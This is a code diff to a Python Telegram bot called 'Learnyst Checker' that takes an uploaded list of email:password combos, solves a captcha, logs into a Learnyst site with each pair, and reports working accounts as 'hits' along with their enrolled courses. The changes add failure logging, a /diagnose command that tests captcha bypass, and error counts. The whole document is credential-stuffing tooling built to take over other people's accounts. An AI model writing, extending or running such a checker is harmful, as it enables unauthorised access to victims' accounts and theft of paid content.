@@ -30,6 +30,7 @@ def authorized(update: Update) -> bool:
 SITE_CFG = lc.discover_site(SITE_URL.rstrip("/"))
 log.info("site cfg: %s", SITE_CFG)
 if not SITE_CFG.get("school_id") or not SITE_CFG.get("site_key"):
+    log.error("discover failed: %s", SITE_CFG)
     raise SystemExit("discover failed: %s" % SITE_CFG)
 
 
@@ -49,10 +50,12 @@ def get_rtoken():
 def check_one(email, password):
     rtoken, err = get_rtoken()
     if err:
+        log.warning("CAPTCHA_ERR %s: %s", email, err)      # ← surfaces the real reason
         return {"email": email, "status": "captcha_err", "reason": err}
     res = lc.do_login(email, password, SITE_CFG["school_id"], rtoken, str(uuid.uuid4()),
                       None, 30, False, SITE_URL.rstrip("/"), SITE_URL)
     if not res["ok"]:
+        log.warning("LOGIN_FAIL %s: %s", email, res["reason"])
         return {"email": email, "status": "failed", "reason": res["reason"]}
     token = res["token"]
     courses, _ = lc.do_enrolled_courses(token, SITE_CFG["school_id"], None, 30, False,
@@ -70,13 +73,30 @@ async def cmd_start(update: Update, context: ContextTypes.DEFAULT_TYPE):
         "<b>Learnyst Checker (free captcha)</b>\n\n"
         "Send a <code>combos.txt</code> (email:password per line).\n"
         f"captcha: <code>{CAPTCHA_SERVICE}</code> · site: <code>{SITE_URL}</code>\n"
-        "⚠️ browser mode = 1 thread, ~5s/combo\n🛑 /stop to halt.",
+        "⚠️ browser mode = 1 thread, ~5s/combo\n"
+        "🩺 /diagnose to test captcha · 🛑 /stop to halt.",
         parse_mode=ParseMode.HTML)
 
 
 async def cmd_stop(update: Update, context: ContextTypes.DEFAULT_TYPE):
     context.user_data["stop"] = True
     await update.message.reply_text("🛑 stopping...")
+
+
+async def cmd_diagnose(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    if not authorized(update):
+        return await update.message.reply_text("🔒 not authorized")
+    msg = await update.message.reply_text("🩺 running captcha diagnostic...")
+    try:
+        t, e = await asyncio.to_thread(get_rtoken)
+        if t:
+            await msg.edit_text(f"✅ captcha OK\ntoken: <code>{t[:40]}...</code>",
+                                parse_mode=ParseMode.HTML)
+        else:
+            await msg.edit_text(f"❌ captcha FAIL\n<code>{e}</code>", parse_mode=ParseMode.HTML)
+    except Exception as ex:
+        await msg.edit_text(f"❌ diagnostic error\n<code>{repr(ex)[:400]}</code>",
+                            parse_mode=ParseMode.HTML)
 
 
 async def on_document(update: Update, context: ContextTypes.DEFAULT_TYPE):
@@ -118,6 +138,7 @@ async def run_batch(update: Update, context: ContextTypes.DEFAULT_TYPE, combos):
         try:
             r = check_one(email, password)
         except Exception as e:
+            log.warning("CHECK_ERR %s: %r", email, e)
             r = {"email": email, "status": "error", "reason": repr(e)[:120]}
         with lock:
             results.append(r)
@@ -157,9 +178,12 @@ async def run_batch(update: Update, context: ContextTypes.DEFAULT_TYPE, combos):
 
     context.user_data["running"] = False
     hits = [r for r in results if r["status"] == "hit"]
+    errs = [r for r in results if r["status"] == "captcha_err"]
     await context.bot.edit_message_text(
         chat_id=chat_id, message_id=status.message_id,
-        text=f"✅ done · {len(results)} checked\n💎 hit {len(hits)} · ❌ bad {state['bad']}",
+        text=(f"✅ done · {len(results)} checked\n"
+              f"💎 hit {len(hits)} · ❌ bad {state['bad']} · ⚠️ err {state['err']}"
+              + (f"\n\n<i>last captcha err: {errs[-1]['reason'][:120]}</i>" if errs else "")),
         parse_mode=ParseMode.HTML)
 
     if hits:
@@ -187,6 +211,7 @@ def main():
     app = Application.builder().token(BOT_TOKEN).build()
     app.add_handler(CommandHandler("start", cmd_start))
     app.add_handler(CommandHandler("stop", cmd_stop))
+    app.add_handler(CommandHandler("diagnose", cmd_diagnose))
     app.add_handler(MessageHandler(filters.Document.ALL, on_document))
     app.add_handler(MessageHandler(filters.TEXT & ~filters.COMMAND, on_text))
     app.run_polling(allowed_updates=Update.ALL_TYPES)
